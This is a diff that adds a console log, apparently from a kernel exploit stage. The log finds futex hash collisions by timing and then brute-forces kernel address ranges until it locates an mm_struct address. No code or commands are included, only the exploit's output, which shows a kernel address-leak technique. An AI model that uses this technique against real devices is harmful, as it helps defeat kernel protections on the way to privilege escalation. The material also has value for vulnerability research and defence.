@@ -1,0 +1,34 @@
+[*] stage2_ks: cpus=8 mm_sz=960 order=3 collisions=8 hashsize=2048
+[33m[*] [0mparameters cpu (16) mm_struct sz (3c0) mm slab order (3) thread cnt (8) collisions (8) mte disabled
+[*] setup done in 0.00s
+[33m[*] [0mstart finding collisisons (threshold >= 250 ticks)
+[33m[*] [0mtarget    0000007d93d450c8 (offset=c8)
+[33m[*] [0m  0000006d93d8d0c8 (verified 3/3, 576 ticks)
+[33m[*] [0m  0000006d93e5b0c8 (verified 3/3, 578 ticks)
+[33m[*] [0m  0000006d944580c8 (verified 3/3, 577 ticks)
+[33m[*] [0m  0000006d94c100c8 (verified 3/3, 576 ticks)
+[33m[*] [0m  0000006d95d9a0c8 (verified 3/3, 576 ticks)
+[33m[*] [0m  0000006d9691c0c8 (verified 3/3, 577 ticks)
+[33m[*] [0m  0000006d96c7f0c8 (verified 3/3, 576 ticks)
+[33m[*] [0mfound 7 collisisons
+[*] find_collisions done in 8.42s state=2
+[33m[*] [0mstart bruteforcing with 8 collisions:
+[33m[*] [0m  futex_addrs[0] = 0000007d93d450c8
+[33m[*] [0m  futex_addrs[1] = 0000006d93d8d0c8
+[33m[*] [0m  futex_addrs[2] = 0000006d93e5b0c8
+[33m[*] [0m  futex_addrs[3] = 0000006d944580c8
+[33m[*] [0m  futex_addrs[4] = 0000006d94c100c8
+[33m[*] [0m  futex_addrs[5] = 0000006d95d9a0c8
+[33m[*] [0m  futex_addrs[6] = 0000006d9691c0c8
+[33m[*] [0m  futex_addrs[7] = 0000006d96c7f0c8
+[33m[*] [0m[  0] start finding mm_struct [ffffffc000000000-ffffffc800000000]
+[33m[*] [0m[  1] start finding mm_struct [ffffffc7c0000000-ffffffd000000000]
+[33m[*] [0m[  2] start finding mm_struct [ffffffcfc0000000-ffffffd800000000]
+[33m[*] [0m[  7] start finding mm_struct [fffffff7c0000000-ffffffffc0000000]
+[33m[*] [0m[  4] start finding mm_struct [ffffffdfc0000000-ffffffe800000000]
+[33m[*] [0m[  3] start finding mm_struct [ffffffd7c0000000-ffffffe000000000]
+[33m[*] [0m[  6] start finding mm_struct [ffffffefc0000000-fffffff800000000]
+[33m[*] [0m[  5] start finding mm_struct [ffffffe7c0000000-fffffff000000000]
+[*] bruteforce hashsize=2048 done in 0.90s -> mm=ffffffdc8145fbc0
+[+] mm_struct=ffffffdc8145fbc0 base=ffffffdc81458000 obj_index=33 hashsize=2048
+[33m[*] [0mdone
